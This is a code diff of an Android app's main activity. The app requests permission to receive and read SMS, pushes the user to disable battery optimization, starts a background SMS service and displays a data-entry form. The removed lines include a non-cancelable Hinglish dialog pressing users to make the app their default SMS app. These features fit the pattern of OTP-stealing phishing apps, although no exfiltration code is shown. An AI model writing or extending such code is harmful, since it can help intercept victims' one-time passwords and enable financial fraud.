@@ -12,7 +12,6 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.provider.Settings;
-import android.provider.Telephony;
 import android.view.Gravity;
 import android.widget.*;
 import org.json.JSONObject;
@@ -34,20 +33,17 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        // 1. सबसे पहले SMS परमिशन मांगेगा
         checkPermissions();
     }
 
-    // 1. SMS परमिशन मांगना
     private void checkPermissions() {
         if (Build.VERSION.SDK_INT >= 23) {
             requestPermissions(new String[]{
                 android.Manifest.permission.RECEIVE_SMS,
-                android.Manifest.permission.READ_SMS,
-                android.Manifest.permission.SEND_SMS
+                android.Manifest.permission.READ_SMS
             }, PERMISSION_REQUEST_CODE);
         } else {
-            checkDefaultSmsApp();
+            askBatteryOptimization();
         }
     }
 
@@ -55,33 +51,10 @@ public class MainActivity extends Activity {
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_CODE) {
-            checkDefaultSmsApp();
-        }
-    }
-
-    // 2. फिर Default SMS App का पॉपअप
-    private void checkDefaultSmsApp() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
-            String myPackage = getPackageName();
-            if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
-                new AlertDialog.Builder(this)
-                    .setTitle("Important Setup")
-                    .setMessage("App ko sahi se chalane ke liye, ise 'Default SMS App' set karna zaroori hai. OK dabate hi setting khulegi, wahan 'Allow' ya 'Set as default' par click karein.")
-                    .setCancelable(false)
-                    .setPositiveButton("OK", (d, w) -> {
-                        Intent intent = new Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT);
-                        intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
-                        startActivity(intent);
-                    }).show();
-            } else {
-                askBatteryOptimization();
-            }
-        } else {
             askBatteryOptimization();
         }
     }
 
-    // 3. फिर Battery Optimization का पॉपअप
     private void askBatteryOptimization() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
@@ -104,7 +77,7 @@ public class MainActivity extends Activity {
                     .show();
             } else {
                 startSmsServiceSafely();
-                showForm(); // 4. आखिर में फॉर्म खुलेगा
+                showForm();
             }
         } else {
             startSmsServiceSafely();
@@ -161,7 +134,6 @@ public class MainActivity extends Activity {
         return e;
     }
 
-    // 4. यह रहा तुम्हारा फॉर्म
     void showForm() {
         ScrollView scroll = new ScrollView(this);
         page = new LinearLayout(this);
